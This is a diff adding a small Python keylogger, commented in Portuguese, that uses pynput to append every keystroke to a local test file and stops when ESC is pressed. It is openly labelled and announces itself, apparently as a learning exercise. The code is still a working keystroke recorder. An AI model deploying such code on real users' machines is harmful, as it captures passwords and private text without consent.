@@ -1,0 +1,21 @@
+from pynput import keyboard
+
+caminho_log = "pasta_teste/registro_teclas.txt"
+
+def quando_pressionar(tecla):
+    try:
+        with open(caminho_log, "a", encoding="utf-8") as arquivo:
+            arquivo.write(f"{tecla.char}")
+    except AttributeError:
+        with open(caminho_log, "a", encoding="utf-8") as arquivo:
+            arquivo.write(f" [{tecla}] ")
+
+def quando_soltar(tecla):
+    # Para o Keylogger ao pressionar ESC
+    if tecla == keyboard.Key.esc:
+        print("Captura encerrada pelo usuário.")
+        return False
+
+print("Iniciando captura de teclas para teste. Pressione ESC para parar.")
+with keyboard.Listener(on_press=quando_pressionar, on_release=quando_soltar) as listener:
+    listener.join()
